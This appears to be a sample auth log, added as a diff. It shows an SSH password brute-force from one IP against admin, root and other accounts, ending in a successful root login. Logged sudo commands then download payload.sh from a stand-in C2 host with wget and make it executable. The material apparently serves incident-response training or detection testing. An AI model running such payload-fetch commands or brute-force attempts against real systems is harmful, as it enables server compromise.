@@ -1,0 +1,13 @@
+Dec 24 08:12:01 web-prod-01 sshd[1021]: Accepted publickey for deploy from 10.0.1.15 port 51234 ssh2
+Dec 24 08:15:22 web-prod-01 sshd[1045]: Failed password for invalid user admin from 185.220.101.42 port 44122 ssh2
+Dec 24 08:15:25 web-prod-01 sshd[1045]: Failed password for invalid user admin from 185.220.101.42 port 44128 ssh2
+Dec 24 08:15:28 web-prod-01 sshd[1048]: Failed password for root from 185.220.101.42 port 44135 ssh2
+Dec 24 08:15:31 web-prod-01 sshd[1048]: Failed password for root from 185.220.101.42 port 44140 ssh2
+Dec 24 08:15:34 web-prod-01 sshd[1051]: Failed password for invalid user test from 185.220.101.42 port 44145 ssh2
+Dec 24 08:15:37 web-prod-01 sshd[1053]: Failed password for root from 185.220.101.42 port 44150 ssh2
+Dec 24 08:16:02 web-prod-01 sshd[1060]: Accepted password for dev_alice from 192.168.1.50 port 53211 ssh2
+Dec 24 08:18:10 web-prod-01 sshd[1072]: Failed password for invalid user ubuntu from 185.220.101.42 port 44210 ssh2
+Dec 24 08:18:13 web-prod-01 sshd[1072]: Failed password for root from 185.220.101.42 port 44215 ssh2
+Dec 24 08:18:16 web-prod-01 sshd[1075]: Accepted password for root from 185.220.101.42 port 44220 ssh2
+Dec 24 08:18:45 web-prod-01 sudo:     root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://malicious-c2.example/payload.sh -O /tmp/p.sh
+Dec 24 08:18:49 web-prod-01 sudo:     root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/chmod +x /tmp/p.sh
